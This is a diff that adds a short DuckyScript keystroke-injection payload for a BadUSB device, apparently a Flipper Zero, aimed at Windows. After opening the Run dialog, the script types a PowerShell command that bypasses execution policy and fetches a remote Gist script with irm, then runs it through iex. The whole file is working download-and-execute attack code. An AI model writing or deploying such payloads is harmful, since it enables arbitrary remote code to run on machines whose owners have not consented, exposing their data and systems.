@@ -1,0 +1,8 @@
+REM Give Windows time after BadUSB enumeration
+DELAY 1200
+GUI r
+DELAY 600
+
+REM Run the raw Gist script in PowerShell
+STRING powershell -NoProfile -ExecutionPolicy Bypass -Command "irm 'https://gist.githubusercontent.com/stefano-flipper/150b3ebe7464c05282a8cd51f16d1365/raw/28e30c3a3b7334eac34d81527c10c61c5758024a/script2.ps1' | iex"
+ENTER
